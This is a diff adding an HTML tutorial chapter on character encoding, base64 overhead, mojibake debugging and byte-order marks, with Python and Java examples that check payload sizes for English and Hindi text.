@@ -1,0 +1,1685 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Encoding, serialization &amp; compression · Deductive Problem Solver</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Geist:wght@400..700&family=Geist+Mono:wght@400..600&family=Newsreader:ital,opsz,wght@0,6..72,400..700;1,6..72,400..700&display=swap">
+<link rel="stylesheet" href="assets/style.css">
+<script src="assets/manifest.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/highlight.min.js" defer></script>
+<script src="assets/app.js" defer></script>
+</head>
+<body data-page="cs-encoding">
+<article class="chapter">
+
+<header class="ch-hero">
+  <p class="eyebrow">CS foundations</p>
+  <h1>Encoding, serialization &amp; compression</h1>
+  <p class="lede">How text becomes bytes, how objects become messages, how messages become smaller, and how you know they arrived intact. After this page you will predict payload sizes before they hit a limit, pick a wire format you can still change next year, decide when compression helps and when it hurts, and debug garbled text from the bytes up.</p>
+  <div class="ch-meta"><span><b>60 min</b> read</span><span><b>4</b> worked examples</span><span>Prerequisite: <a href="dsa-strings.html#unicode">Unicode basics</a> helps</span></div>
+</header>
+
+<div class="hook">
+  <div class="hook-label">Before you read</div>
+  <p class="hook-q">A Lambda reads commentary events from Kinesis and keeps the latest 200 lines per match in one DynamoDB item. In staging the biggest item was 190 KB, comfortably under DynamoDB’s 400 KB item limit. The week Hindi commentary went live, writes started failing with <code>ValidationException: Item size has exceeded the maximum allowed size</code>. Same number of lines per match. No code change.</p>
+  <p>A teammate fixed it in an afternoon: “gzip everything”. Items shrank, errors stopped. Two weeks later the read API’s p99 latency was worse than before the fix, while p50 had barely moved. Two questions: where did the extra bytes come from, and how did compression make the slow requests slower? Write down a guess for each. Worked examples 1 and 4 answer them with numbers.</p>
+</div>
+
+<h2 id="layers">Four questions, four layers</h2>
+
+<p>Take the word <code>café</code> and send it to another service. Before it leaves your process it is a string object. On the wire it is bytes. Somewhere in between, four separate decisions get made, often by four different libraries, and most bugs on this page come from someone confusing one decision with another.</p>
+
+<dl class="terms">
+  <dt>Character encoding</dt>
+  <dd>How text becomes bytes. <code>café</code> is 5 bytes in UTF-8 and 8 bytes in UTF-16. Same text, different bytes.</dd>
+  <dt>Serialization</dt>
+  <dd>How a structured value (an object, a record, a map) becomes a byte sequence another program can rebuild. JSON, Protobuf, Avro and Parquet are serialization formats. Also called <em>encoding</em> in Kleppmann’s book, which adds to the confusion.</dd>
+  <dt>Binary-to-text encoding</dt>
+  <dd>How arbitrary bytes are written using only “safe” characters, so they can travel inside text: base64, hex, percent-encoding. Always makes data bigger.</dd>
+  <dt>Compression</dt>
+  <dd>How bytes become fewer bytes by removing redundancy. gzip, zstd, brotli, lz4, snappy. Only works when there is redundancy to remove.</dd>
+  <dt>Integrity check</dt>
+  <dd>A short value computed from the bytes so the receiver can tell whether they changed: CRC32, SHA-256, HMAC. Some catch accidents only; some catch attackers.</dd>
+</dl>
+
+<p>None of these is <em>encryption</em>. Encryption is the only one that needs a secret key to undo, and the only one designed so that someone without the key learns nothing. Base64 looks scrambled to a human, which is why it keeps getting mistaken for protection. The full treatment of encryption, signing and keys is in <a href="cs-auth-crypto.html">Authentication, authorisation &amp; crypto</a>; this page stays on the keyless side.</p>
+
+<div class="table-wrap">
+<table>
+  <thead><tr><th>Layer</th><th>Question it answers</th><th>Size effect</th><th>Needs a key?</th><th>Typical bug</th></tr></thead>
+  <tbody>
+    <tr><td>Character encoding</td><td>Which bytes represent this text?</td><td>1–4 bytes per character in UTF-8</td><td>No</td><td>Mojibake; byte limits hit by “short” text</td></tr>
+    <tr><td>Serialization</td><td>Which bytes represent this object?</td><td>JSON large, Protobuf small</td><td>No</td><td>Lost precision; consumers broken by a schema change</td></tr>
+    <tr><td>Binary-to-text</td><td>How do bytes travel through a text channel?</td><td>+33% (base64), +100% (hex)</td><td>No</td><td>Payload over a size limit</td></tr>
+    <tr><td>Compression</td><td>Can the same information use fewer bytes?</td><td>Smaller if redundant, slightly larger if not</td><td>No</td><td>CPU burned for no gain; latency up</td></tr>
+    <tr><td>Integrity</td><td>Did the bytes change?</td><td>+4 to +32 bytes</td><td>Only for HMAC/signatures</td><td>Using a CRC as tamper protection</td></tr>
+    <tr><td>Encryption</td><td>Can only the intended reader read it?</td><td>Small fixed overhead</td><td>Yes</td><td>Covered in <a href="cs-auth-crypto.html">the crypto page</a></td></tr>
+  </tbody>
+</table>
+</div>
+
+<figure class="fig-wide">
+  <div class="fig-frame">
+    <svg class="dg" viewBox="0 0 900 430" role="img" aria-label="The word café passes through four layers. As text it is 4 characters. As Unicode it is 4 code points, U+0063 U+0061 U+0066 U+00E9. Encoded as UTF-8 it is 5 bytes, 63 61 66 C3 A9, because é takes two bytes. Base64 turns those 5 bytes into 8 characters, Y2Fmw6k=. Embedded as a JSON string with quotes it is 10 bytes. Every layer is reversible without a key.">
+      <defs>
+        <marker id="cs-encoding-f1-ah" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z" class="ah-strong"/></marker>
+      </defs>
+      <text x="16" y="28" class="t-title">One word, four representations</text>
+      <text x="16" y="48" class="t-small t-muted">each arrow is a separate decision, usually made by a separate library</text>
+
+      <text x="16" y="91" class="t-body">Text</text>
+      <rect x="220" y="66" width="440" height="40" rx="8" class="box-accent"/>
+      <text x="440" y="91" text-anchor="middle">café</text>
+      <text x="680" y="91" class="t-small t-muted">4 characters</text>
+
+      <line x1="440" y1="106" x2="440" y2="132" class="edge-strong" marker-end="url(#cs-encoding-f1-ah)"/>
+      <text x="452" y="124" class="t-small t-muted">look up in Unicode</text>
+
+      <text x="16" y="161" class="t-body">Code points</text>
+      <rect x="220" y="136" width="440" height="40" rx="8" class="box"/>
+      <text x="440" y="161" text-anchor="middle">U+0063 U+0061 U+0066 <tspan class="t-accent">U+00E9</tspan></text>
+      <text x="680" y="161" class="t-small t-muted">4 numbers, no bytes yet</text>
+
+      <line x1="440" y1="176" x2="440" y2="202" class="edge-strong" marker-end="url(#cs-encoding-f1-ah)"/>
+      <text x="452" y="194" class="t-small t-muted">character encoding: UTF-8</text>
+
+      <text x="16" y="231" class="t-body">Bytes</text>
+      <rect x="220" y="206" width="440" height="40" rx="8" class="box"/>
+      <text x="440" y="231" text-anchor="middle">63 61 66 <tspan class="t-accent">C3 A9</tspan></text>
+      <text x="680" y="225" class="t-small t-muted">5 bytes in UTF-8</text>
+      <text x="680" y="241" class="t-small t-muted">(8 bytes in UTF-16)</text>
+
+      <line x1="440" y1="246" x2="440" y2="272" class="edge-strong" marker-end="url(#cs-encoding-f1-ah)"/>
+      <text x="452" y="264" class="t-small t-muted">binary-to-text: base64</text>
+
+      <text x="16" y="301" class="t-body">Safe text</text>
+      <rect x="220" y="276" width="440" height="40" rx="8" class="box"/>
+      <text x="440" y="301" text-anchor="middle">Y2Fmw6k=</text>
+      <text x="680" y="295" class="t-small t-muted">8 characters</text>
+      <text x="680" y="311" class="t-small t-muted">= 4 × ⌈5 ÷ 3⌉</text>
+
+      <line x1="440" y1="316" x2="440" y2="342" class="edge-strong" marker-end="url(#cs-encoding-f1-ah)"/>
+      <text x="452" y="334" class="t-small t-muted">serialization: JSON string</text>
+
+      <text x="16" y="371" class="t-body">In a message</text>
+      <rect x="220" y="346" width="440" height="40" rx="8" class="box"/>
+      <text x="440" y="371" text-anchor="middle">"Y2Fmw6k="</text>
+      <text x="680" y="371" class="t-small t-muted">10 bytes, double the text</text>
+
+      <text x="16" y="414" class="t-small t-trap">Every layer is reversible by anyone. None of them hides anything, and none makes anything smaller.</text>
+    </svg>
+  </div>
+  <figcaption><b>Layers multiply.</b> Read top to bottom: each step is a choice (which encoding, which binary-to-text scheme, which format). A 4-character word became 10 bytes without anyone deciding to double it. The hook’s item limit was broken by exactly this kind of stacking.</figcaption>
+</figure>
+
+<p>The habit this page trains: when a size, a character or a number looks wrong, ask <em>which layer</em> it is wrong at, and look at the actual bytes at each boundary. That is the <a href="moves-search.html#decompose">Decompose</a> move followed by <a href="moves-search.html#bisect">Bisect</a>: a pipeline of five layers has four boundaries, and a hex dump at the middle one halves the search.</p>
+
+<h2 id="text">Bits, bytes and text</h2>
+
+<h3 id="charsets">Character sets versus encodings</h3>
+
+<p>A <strong>character set</strong> assigns numbers to characters. Unicode says <code>é</code> is number 233, written U+00E9, and that the Devanagari letter <code>क</code> is U+0915. These numbers are <strong>code points</strong>. Unicode does not say how to store them.</p>
+
+<p>An <strong>encoding</strong> says how code points become bytes. UTF-8, UTF-16 and UTF-32 are three encodings of the same character set. Older encodings such as ASCII, ISO-8859-1 (Latin-1) and Windows-1252 (often called cp1252, the default on many Windows systems for Western languages) are character set and encoding in one: they cover at most 256 characters and use one byte each. When someone says “the file is in Unicode”, ask which encoding. They usually mean UTF-8; on Windows tooling they sometimes mean UTF-16.</p>
+
+<p>UTF-8 won the web and most of the backend for three reasons you can see in its byte layout:</p>
+
+<div class="table-wrap">
+<table>
+  <thead><tr><th>Code points</th><th>Bytes</th><th>Bit pattern</th><th>Examples</th></tr></thead>
+  <tbody>
+    <tr><td>U+0000–U+007F</td><td class="num">1</td><td><code>0xxxxxxx</code></td><td>ASCII: <code>a</code>, <code>{</code>, digits</td></tr>
+    <tr><td>U+0080–U+07FF</td><td class="num">2</td><td><code>110xxxxx 10xxxxxx</code></td><td><code>é</code> (C3 A9), Cyrillic, Arabic, Hebrew</td></tr>
+    <tr><td>U+0800–U+FFFF</td><td class="num">3</td><td><code>1110xxxx 10xxxxxx 10xxxxxx</code></td><td>Devanagari <code>क</code> (E0 A4 95), Chinese, Japanese, <code>€</code>, curly quotes</td></tr>
+    <tr><td>U+10000–U+10FFFF</td><td class="num">4</td><td><code>11110xxx 10xxxxxx ×3</code></td><td>Most emoji, rare scripts</td></tr>
+  </tbody>
+</table>
+</div>
+
+<ol>
+  <li><strong>ASCII-compatible.</strong> Any ASCII file is already valid UTF-8, byte for byte. Every JSON key, HTTP header and log keyword you write in English costs one byte per character.</li>
+  <li><strong>Self-synchronising.</strong> Continuation bytes always start with <code>10</code>, lead bytes never do. Land in the middle of a stream and you can find the next character boundary by skipping at most three bytes. It also means a truncated or corrupted character damages only itself.</li>
+  <li><strong>No byte-order question.</strong> UTF-16 stores 16-bit units, so it has big-endian and little-endian variants and needs a marker to tell them apart. UTF-8 works in single bytes and has none of that.</li>
+</ol>
+
+<p>The cost is that UTF-8 is not fixed-width. English text is one byte per character, accented Latin two, Hindi and Chinese three, emoji four. Any limit expressed in bytes now depends on the language of the content. That one fact is half of the hook.</p>
+
+<h3 id="java-python">What Java and Python actually hold</h3>
+
+<p>Java’s <code>String</code> behaves as a sequence of UTF-16 code units. <code>char</code> is 16 bits, <code>length()</code> counts code units, and characters above U+FFFF (most emoji) take two <code>char</code>s, a <em>surrogate pair</em>. Since JDK 9, strings that contain only Latin-1 characters are stored one byte per character internally (“compact strings”, JEP 254), but that is a memory optimisation; the API still behaves as UTF-16.</p>
+
+<p>Python 3’s <code>str</code> is a sequence of code points, and <code>len()</code> counts code points. Neither language’s length tells you the byte length. For that you encode: <code>len(s.encode("utf-8"))</code> or <code>s.getBytes(StandardCharsets.UTF_8).length</code>.</p>
+
+<p>The bigger day-to-day risk is the <strong>default charset</strong>, the encoding a library uses when you do not pass one. Before JDK 18, <code>new String(bytes)</code>, <code>getBytes()</code>, <code>FileReader</code> and <code>FileWriter</code> without a charset used the platform default, which was UTF-8 on most Linux servers and Windows-1252 on many Windows laptops. Code tested on a Mac and deployed on Linux worked; the same code run by a colleague on Windows corrupted every accented name. JEP 400 made UTF-8 the default from JDK 18. Before Python 3.15, <code>open()</code> uses the locale’s encoding unless you pass <code>encoding=</code>; PEP 686 makes UTF-8 mode the default from Python 3.15. Until every runtime you deploy to has those defaults, write the charset explicitly every time bytes and text meet. It costs one argument and removes a class of “works on my machine” bugs.</p>
+
+<aside class="callout trap">
+  <p class="callout-title" data-icon="!">The trap</p>
+  <p>Calling <code>getBytes()</code> or <code>new String(bytes)</code> with no charset in Java, or <code>open(path)</code> with no <code>encoding</code> in Python. Smallest counterexample: write <code>"José"</code> on a JDK 17 machine whose default is Windows-1252, read it on Linux as UTF-8. You get <code>Jos&#xFFFD;</code>, and the <code>é</code> is unrecoverable.</p>
+</aside>
+
+<h3 id="lengths">Byte length is not string length</h3>
+
+<p>Almost every limit you hit in production is in bytes, and almost every check you write is in characters. A few you will meet:</p>
+
+<ul>
+  <li><strong>DynamoDB</strong>: an item is at most 400 KB, counting attribute names and values as UTF-8 bytes. Partition keys have their own byte limit.</li>
+  <li><strong>S3</strong>: object keys are at most 1,024 bytes of UTF-8. A 400-character key in Hindi is over the limit.</li>
+  <li><strong>Kinesis, SQS, Lambda payloads</strong>: all byte limits, and several have been raised in the last two years. Check the current values in <a href="sys-aws.html#kds-limits">Your stack</a> before quoting one.</li>
+  <li><strong>Databases</strong>: PostgreSQL and MySQL count <code>VARCHAR(n)</code> in characters; Oracle’s <code>VARCHAR2(n)</code> counts bytes by default. The same migration script means different things on each.</li>
+  <li><strong>HTTP headers and cookies</strong>: servers and proxies cap header bytes. A JWT full of non-ASCII claims grows faster than you expect.</li>
+</ul>
+
+<p>The Unicode page covers the four meanings of “character” (byte, code unit, code point, grapheme) with a table of examples, why reversing or truncating a string can split an emoji, and normalisation (NFC versus NFD), which makes two identical-looking <code>é</code>s compare unequal. Read <a href="dsa-strings.html#unicode">Unicode: what is a “character”?</a> once; it will not be repeated here. The rule to carry: <strong>measure limits in the unit the limit uses</strong>, which is nearly always UTF-8 bytes, and truncate on a character boundary, never in the middle of a multi-byte sequence.</p>
+
+<div class="misfit" id="ff-enc-utf8-length">
+  <p class="misfit-head"><span>Looks like it fits</span>Checking a byte limit with <code>len()</code> or <code>length()</code></p>
+  <dl>
+    <dt>Why it tempts</dt><dd>For English test data, characters and UTF-8 bytes are the same number, so every test passes.</dd>
+    <dt class="fail">Why it fails</dt><dd>UTF-8 uses 2–4 bytes for anything outside ASCII. A check of “at most 1,024 characters” lets through up to 4,096 bytes.</dd>
+    <dt>Breaking input</dt><dd><code>"नमस्ते"</code>: Java <code>length()</code> is 6, UTF-8 length is 18 (checked in the code in <a href="#base64">the base64 section</a>).</dd>
+    <dt class="instead">Use instead</dt><dd>Encode, then measure: <code>len(s.encode("utf-8"))</code>, <code>s.getBytes(UTF_8).length</code>. Truncate by bytes on a code point boundary.</dd>
+    <dt>Tell-tale sign</dt><dd>The limit’s documentation says “bytes” or “KB”, and the content is user-generated or multilingual.</dd>
+  </dl>
+</div>
+
+<h3 id="bom">The byte order mark</h3>
+
+<p>The <strong>byte order mark</strong> (BOM) is the character U+FEFF placed at the start of a file. In UTF-16 it tells the reader which byte order follows (<code>FE FF</code> or <code>FF FE</code>). In UTF-8 it has no byte order to mark, but Windows tools add it anyway as a signature: the three bytes <code>EF BB BF</code>. Excel’s “CSV UTF-8” export writes it, and Excel uses it on import to decide the file is UTF-8 rather than the local Windows code page.</p>
+
+<p>Your code usually does not want it. Python’s <code>"utf-8"</code> codec keeps it as an invisible character at the start of the text; the <code>"utf-8-sig"</code> codec strips it if present. Java’s UTF-8 decoder never strips it. The symptom is a CSV whose first column cannot be found by name: the header is <code>﻿id</code>, not <code>id</code>, and it prints as <code>id</code> in every log line. Worked example 2 hits exactly this.</p>
+
+<h3 id="mojibake">Debugging mojibake</h3>
+
+<p><strong>Mojibake</strong> (Japanese for “character transformation”) is text decoded with a different encoding from the one that wrote it. It is not random: each wrong pairing leaves a recognisable fingerprint, so you can read the bug from the screen.</p>
+
+<div class="table-wrap">
+<table>
+  <thead><tr><th>You see</th><th>Instead of</th><th>What happened</th><th>Recoverable?</th></tr></thead>
+  <tbody>
+    <tr><td><code>JosÃ©</code>, <code>â€™</code></td><td><code>José</code>, <code>’</code></td><td>UTF-8 bytes decoded as Windows-1252 or Latin-1. Each multi-byte character becomes 2–3 Western characters, often starting with <code>Ã</code> or <code>â</code>.</td><td>Usually: re-encode with the wrong charset, decode as UTF-8</td></tr>
+    <tr><td><code>ÃƒÂ©</code></td><td><code>é</code></td><td>The mistake happened twice (garbled text saved as UTF-8 and misread again).</td><td>Usually, by undoing twice</td></tr>
+    <tr><td><code>Jos&#xFFFD;</code></td><td><code>José</code></td><td>Bytes that are not valid UTF-8 (often Latin-1 or Windows-1252) decoded as UTF-8. The decoder put U+FFFD, the replacement character, in place of each bad sequence.</td><td>No: the original byte was thrown away</td></tr>
+    <tr><td><code>Jos?</code></td><td><code>José</code></td><td>Text <em>encoded</em> into a charset that has no such character (a Latin-1 column, an old MySQL <code>utf8</code> column receiving an emoji).</td><td>No</td></tr>
+    <tr><td><code>Jos\u00e9</code></td><td><code>José</code></td><td>A JSON or Java escape shown as raw text, usually because a JSON string was serialised twice.</td><td>Yes: parse one more time</td></tr>
+  </tbody>
+</table>
+</div>
+
+<p>The repair method follows the <a href="method.html">SOLVED</a> loop. <b>State</b> it as “which hop decoded with the wrong charset?” <b>Organise</b> a model: list every hop where bytes became text or text became bytes (file upload, HTTP body, database driver, ORM, template, browser). <b>Look</b> at the bytes, not the rendered text: <code>xxd</code>, <code>hexdump -C</code>, or <code>s.encode("utf-8").hex(" ")</code>. If the database holds <code>C3 A9</code> for <code>é</code>, storage is right and the fault is later; if it holds <code>C3 83 C2 A9</code>, it was double-encoded on the way in. Then <a href="moves-search.html#bisect">Bisect</a> the hops.</p>
+
+<aside class="callout note">
+  <p class="callout-title" data-icon="·">Note</p>
+  <p>MySQL’s <code>utf8</code> charset is an alias for <code>utf8mb3</code>, which stores at most 3 bytes per character and cannot hold most emoji. The real UTF-8 is <code>utf8mb4</code>. If an old schema throws “Incorrect string value” on an emoji, this is why.</p>
+</aside>
+
+<p>The code below reproduces each fingerprint, the repair, the lossy direction and the BOM problem, so you can recognise them in a log line.</p>
+
+<div class="code-tabs">
+<pre><code class="language-python">import csv
+import io
+
+if __name__ == "__main__":
+    name = "José Đoković"
+    utf8 = name.encode("utf-8")
+
+    # Classic mojibake: UTF-8 bytes decoded with a single-byte Windows code page.
+    garbled = utf8.decode("cp1252", errors="replace")
+    print(garbled)
+    assert garbled.startswith("JosÃ©")
+    # It is reversible while no byte was lost: re-encode with the wrong charset, decode right.
+    assert "JosÃ©".encode("cp1252").decode("utf-8") == "José"
+    # Curly apostrophe U+2019 is three UTF-8 bytes: E2 80 99 -&gt; "â€™" in cp1252.
+    assert "’".encode("utf-8").decode("cp1252") == "â€™"
+    # Double encoding: garbled text saved as UTF-8 and misread again.
+    assert "é".encode().decode("cp1252").encode().decode("cp1252") == "ÃƒÂ©"
+
+    # The opposite direction loses data: Latin-1 bytes are not valid UTF-8.
+    latin1 = "José".encode("latin-1")                  # b'Jos\xe9'
+    assert latin1.decode("utf-8", errors="replace") == "Jos&#xFFFD;"   # &#xFFFD; replacement char: é is gone
+
+    # BOM: Excel's "CSV UTF-8" export starts with EF BB BF. Plain utf-8 keeps it in the first header.
+    data = "﻿id,name\n1,José\n".encode("utf-8")
+    assert data[:3] == b"\xef\xbb\xbf"
+    rows = list(csv.DictReader(io.StringIO(data.decode("utf-8"))))
+    assert "id" not in rows[0] and "﻿id" in rows[0]           # row["id"] -&gt; KeyError
+    rows = list(csv.DictReader(io.StringIO(data.decode("utf-8-sig"))))
+    assert rows[0]["id"] == "1" and rows[0]["name"] == "José"
+    print("all checks passed")</code></pre>
+<pre><code class="language-java">import java.io.BufferedReader;
+import java.io.ByteArrayInputStream;
+import java.io.InputStreamReader;
+import java.nio.charset.Charset;
+import java.nio.charset.StandardCharsets;
+
+public class Mojibake {
+    static void check(boolean ok, String msg) { if (!ok) throw new AssertionError(msg); }
+
+    public static void main(String[] args) throws Exception {
+        Charset cp1252 = Charset.forName("windows-1252");
+        byte[] utf8 = "José".getBytes(StandardCharsets.UTF_8);
+
+        String garbled = new String(utf8, cp1252);
+        check(garbled.equals("JosÃ©"), "UTF-8 read as cp1252");
+        check(new String(garbled.getBytes(cp1252), StandardCharsets.UTF_8).equals("José"), "repair");
+        check(new String("’".getBytes(StandardCharsets.UTF_8), cp1252).equals("â€™"), "apostrophe");
+
+        byte[] latin1 = "José".getBytes(StandardCharsets.ISO_8859_1);
+        check(new String(latin1, StandardCharsets.UTF_8).equals("Jos&#xFFFD;"), "invalid UTF-8 -&gt; U+FFFD");
+
+        // Java's UTF-8 decoder does not strip a BOM. The first header becomes "﻿id".
+        byte[] csv = "﻿id,name\n1,José\n".getBytes(StandardCharsets.UTF_8);
+        try (BufferedReader r = new BufferedReader(new InputStreamReader(new ByteArrayInputStream(csv), StandardCharsets.UTF_8))) {
+            String header = r.readLine();
+            check(!header.startsWith("id") &amp;&amp; header.charAt(0) == '﻿', "BOM survives decoding");
+            if (header.startsWith("﻿")) header = header.substring(1);
+            check(header.split(",")[0].equals("id"), "stripped");
+            check(r.readLine().equals("1,José"), "row");
+        }
+        // Since JDK 18 the default charset is UTF-8 (JEP 400); still pass charsets explicitly.
+        System.out.println("default charset: " + Charset.defaultCharset());
+        System.out.println("all checks passed");
+    }
+}</code></pre>
+</div>
+<p class="code-note"><code>Đ</code> (U+0110) becomes <code>C4 90</code> in UTF-8, and <code>0x90</code> is unassigned in Windows-1252, so Python inserts a replacement character there and the repair trick no longer works for that name. Java’s <code>windows-1252</code> decoder also maps unassigned bytes to U+FFFD by default. Once a <code>&#xFFFD;</code> appears, go back to the source bytes.</p>
+
+<details class="think">
+  <summary><span class="q">A support ticket says customer names show as “Ã¶” in an email but correctly in the admin UI. Where do you look first?</span></summary>
+  <div class="a"><p><code>Ã¶</code> is the fingerprint of <code>ö</code> (UTF-8 <code>C3 B6</code>) read as Windows-1252. The admin UI is right, so the stored bytes are right. The fault is on the email path: most likely the email body is UTF-8 but its <code>Content-Type</code> header declares no charset or a wrong one, so the mail client guesses. Check the raw message headers before touching the database.</p></div>
+</details>
+
+<h2 id="binary-to-text">Binary-to-text encodings</h2>
+
+<p>JSON cannot hold raw bytes. Neither can an HTTP header, a URL, an email body, an XML attribute or a CloudWatch log line. They are text channels: some byte values are forbidden, some have special meaning, some get rewritten in transit (line endings, trailing spaces). When binary data has to cross one, you encode it as a restricted set of characters that every text channel passes through untouched. You pay in size.</p>
+
+<h3 id="base64">Base64 and the 33% tax</h3>
+
+<p>Base64 takes 3 bytes (24 bits), cuts them into four 6-bit groups, and writes each group as one of 64 characters: <code>A–Z a–z 0–9 + /</code>. Three bytes in, four characters out: output is 4/3 of the input, about 33% bigger. When the input is not a multiple of 3, the last group is padded with <code>=</code> so the output length is always a multiple of 4. The exact size is <code>4 × ⌈n / 3⌉</code>.</p>
+
+<p>Variants you will meet:</p>
+<ul>
+  <li><strong>Standard</strong> (RFC 4648): the alphabet above, with padding. <code>java.util.Base64.getEncoder()</code>, Python <code>base64.b64encode</code>.</li>
+  <li><strong>base64url</strong>: replaces <code>+</code> and <code>/</code> (which mean something in URLs and file paths) with <code>-</code> and <code>_</code>. JWTs use it <em>without</em> padding. Decoding a JWT segment with the standard decoder fails on <code>-</code>, <code>_</code> or the missing <code>=</code>: a classic first-day bug.</li>
+  <li><strong>MIME</strong>: standard alphabet with a line break every 76 characters, for email. Java’s <code>getMimeEncoder()</code> adds <code>\r\n</code>; Python’s <code>encodebytes</code> adds <code>\n</code>. Decoders that do not expect line breaks reject it.</li>
+</ul>
+
+<p><strong>Hex</strong> (base16) writes each byte as two characters, <code>0–9 a–f</code>: 100% overhead, but trivially readable, which is why hashes and IDs are shown in hex. Use base64 when size matters, hex when a human will read or compare it.</p>
+
+<p>The code measures the formula against the library, checks the variants, and then reproduces the hook: a commentary event serialised with Python’s defaults, embedded as a string inside an envelope, then base64-encoded.</p>
+
+<div class="code-tabs">
+<pre><code class="language-python">import base64
+import json
+import math
+
+
+def b64_len(n: int) -&gt; int:
+    # Every 3 input bytes become 4 output characters; the last group is padded to 4.
+    return 4 * math.ceil(n / 3)
+
+
+def json_string_len(text: str) -&gt; int:
+    # Size of `text` once embedded as a JSON string value (quotes and escapes included).
+    return len(json.dumps(text, ensure_ascii=False).encode("utf-8"))
+
+
+if __name__ == "__main__":
+    # 1. The base64 formula, checked against the library for every size up to 3,000.
+    for n in range(3000):
+        data = bytes(i % 256 for i in range(n))
+        assert len(base64.b64encode(data)) == b64_len(n), n
+    print("base64 of 300,000 bytes:", b64_len(300_000), "chars, ratio", b64_len(300_000) / 300_000)
+
+    # 2. base64url swaps + and / for - and _, and JWTs drop the '=' padding.
+    raw = bytes([0xFB, 0xFF, 0xBF])
+    assert base64.b64encode(raw) == b"+/+/"
+    assert base64.urlsafe_b64encode(raw) == b"-_-_"
+    assert base64.urlsafe_b64encode(b"ab").rstrip(b"=") == b"YWI"
+
+    # 3. MIME base64 (email) adds CRLF every 76 chars: about 2.6% more on top.
+    mime = base64.encodebytes(bytes(57 * 100))  # Python inserts "\n" every 76 chars
+    assert len(mime) == 100 * 77
+
+    # 4. Hex doubles the size.
+    assert len(bytes(1000).hex()) == 2000
+
+    # 5. Layers stack. A commentary event is serialised with Python's defaults,
+    #    embedded as a *string* inside an envelope, then base64-encoded "to be safe".
+    def wire_size(text: str) -&gt; tuple[int, int]:
+        event = {"matchId": "SM101", "text": text}
+        utf8 = len(json.dumps(event, ensure_ascii=False).encode("utf-8"))
+        inner = json.dumps(event)                 # default ensure_ascii=True: \uXXXX escapes
+        embedded = json.dumps(inner)              # every " and \ gets another backslash
+        return utf8, b64_len(len(embedded.encode("utf-8")))
+
+    en = wire_size("Huge pressure on serve, Alcaraz saves break point")
+    hi = wire_size("सर्विस पर ज़बरदस्त दबाव, अल्काराज़ ने ब्रेक पॉइंट बचाया")
+    print(f"English: {en[0]} B as UTF-8 JSON -&gt; {en[1]} B on the wire ({en[1] / en[0]:.2f}x)")
+    print(f"Hindi:   {hi[0]} B as UTF-8 JSON -&gt; {hi[1]} B on the wire ({hi[1] / hi[0]:.2f}x)")
+    assert en == (81, 124) and hi == (179, 500)
+
+    # 6. ensure_ascii=True (Python's default) writes non-ASCII as \uXXXX escapes.
+    assert json.dumps("é") == '"\\u00e9"'               # 8 bytes instead of 4
+    assert len(json.dumps("👍")) == 14                  # a surrogate pair: \ud83d\udc4d
+    assert len(json.dumps("👍", ensure_ascii=False).encode()) == 6
+    print("all checks passed")</code></pre>
+<pre><code class="language-java">import java.nio.charset.StandardCharsets;
+import java.util.Base64;
+
+public class LayerSizes {
+    static void check(boolean ok, String msg) { if (!ok) throw new AssertionError(msg); }
+
+    static int b64Len(int n) { return 4 * ((n + 2) / 3); }   // ceil(n / 3) groups of 4 chars
+
+    // Minimal JSON string escaper. asciiOnly mimics Python's json.dumps default.
+    static String jsonString(String s, boolean asciiOnly) {
+        StringBuilder sb = new StringBuilder("\"");
+        for (char c : s.toCharArray()) {               // char = one UTF-16 code unit
+            if (c == '"' || c == '\\') sb.append('\\').append(c);
+            else if (c &lt; 0x20 || (asciiOnly &amp;&amp; c &gt; 0x7F)) sb.append(String.format("\\u%04x", (int) c));
+            else sb.append(c);
+        }
+        return sb.append('"').toString();
+    }
+
+    static int utf8(String s) { return s.getBytes(StandardCharsets.UTF_8).length; }
+
+    static int[] wireSize(String text) {
+        String compact = "{\"matchId\": \"SM101\", \"text\": " + jsonString(text, false) + "}";
+        String inner = "{\"matchId\": \"SM101\", \"text\": " + jsonString(text, true) + "}";
+        String embedded = jsonString(inner, true);     // the event as a string inside an envelope
+        return new int[] {utf8(compact), b64Len(utf8(embedded))};
+    }
+
+    public static void main(String[] args) {
+        Base64.Encoder enc = Base64.getEncoder();
+        for (int n = 0; n &lt; 3000; n++) {
+            check(enc.encode(new byte[n]).length == b64Len(n), "formula at " + n);
+        }
+        byte[] raw = {(byte) 0xFB, (byte) 0xFF, (byte) 0xBF};
+        check(enc.encodeToString(raw).equals("+/+/"), "standard alphabet");
+        check(Base64.getUrlEncoder().encodeToString(raw).equals("-_-_"), "url alphabet");
+        check(Base64.getUrlEncoder().withoutPadding().encodeToString("ab".getBytes()).equals("YWI"), "no padding");
+        // MIME encoder: CRLF after every 76 chars (not after the last line).
+        check(Base64.getMimeEncoder().encode(new byte[5700]).length == 7600 + 99 * 2, "mime");
+
+        int[] en = wireSize("Huge pressure on serve, Alcaraz saves break point");
+        int[] hi = wireSize("सर्विस पर ज़बरदस्त दबाव, अल्काराज़ ने ब्रेक पॉइंट बचाया");
+        System.out.printf("English: %d B -&gt; %d B (%.2fx)%n", en[0], en[1], (double) en[1] / en[0]);
+        System.out.printf("Hindi:   %d B -&gt; %d B (%.2fx)%n", hi[0], hi[1], (double) hi[1] / hi[0]);
+        check(en[0] == 81 &amp;&amp; en[1] == 124, "english sizes");
+        check(hi[0] == 179 &amp;&amp; hi[1] == 500, "hindi sizes");
+
+        // Characters versus bytes: Java's length() counts UTF-16 code units.
+        String hindi = "नमस्ते";
+        check(hindi.length() == 6 &amp;&amp; utf8(hindi) == 18, "3 bytes per Devanagari code point");
+        System.out.println("all checks passed");
+    }
+}</code></pre>
+</div>
+<p class="code-note">Python’s <code>json.dumps</code> defaults to <code>ensure_ascii=True</code>, which writes every non-ASCII character as a <code>\uXXXX</code> escape: 6 bytes for a Devanagari letter that is 3 bytes in UTF-8, and 12 bytes for an emoji (two escapes for the surrogate pair). Java has no JSON library in the standard library, so the Java version escapes by hand in the same way Python does; real code would use Jackson, which writes UTF-8 by default.</p>
+
